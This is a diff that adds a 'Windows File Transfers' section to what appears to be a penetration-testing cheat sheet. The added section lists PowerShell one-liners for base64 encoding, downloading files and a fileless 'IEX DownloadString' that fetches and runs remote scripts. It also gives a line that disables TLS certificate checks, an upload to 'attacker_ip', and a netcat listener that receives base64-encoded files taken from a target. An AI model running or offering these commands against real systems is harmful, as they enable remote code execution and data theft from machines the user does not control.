@@ -349,6 +349,46 @@ PHP:  `php -S 0.0.0.0:8000`
 Ruby: `ruby -run -ehttpd . -p8000`
 Download from the server: `wget http://target_ip:port/filename`
 
+## Windows File Transfers
+
+### PowerShell
+
+1.  Base64:
+
+*  Decode:  ` [IO.File]::WriteAllBytes("C:\path\to\file", [Convert]::FromBase64String("<base64_string>"))`
+
+*  Encode:  ` [Convert]::ToBase64String((Get-Content -path "C:\path\to\file" -Encoding Byte))`
+
+*  Verify:   `Get-FileHash filename -Algorithm md5`
+
+2. Web Downloads:
+
+* Download & Save: (New-Object Net.WebClient).DownloadFile('http://example.com/file', 'C:\path\to\save\file')
+
+* Fileless: IEX (New-Object Net.WebClient).DownloadString('http://example.com/script.ps1')
+* Invoke-WebRequest: Invoke-WebRequest http://example.com/file -OutFile file
+
+* Bypass Errors:
+`Invoke-WebRequest ... -UseBasicParsing`
+`[System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true}`
+
+3. Web Uploads:
+
+Requires web server on attacker (e.g., Python's uploadserver)
+
+* `PSUpload.ps1: Invoke-FileUpload -Uri http://attacker_ip:8000/upload -File C:\path\to\file`
+
+4. Base64 w/ Netcat:
+
+Target:
+`$b64 = [convert]::ToBase64String((Get-Content -Path 'C:\path\to\file' -Encoding Byte))`
+
+`Invoke-WebRequest -Uri http://attacker_ip:8000/ -Method POST -Body $b64`
+
+Attacker:
+`nc -lvnp 8000 > output.b64`
+`cat output.b64 | base64 -d > filename`
+
 
 
 
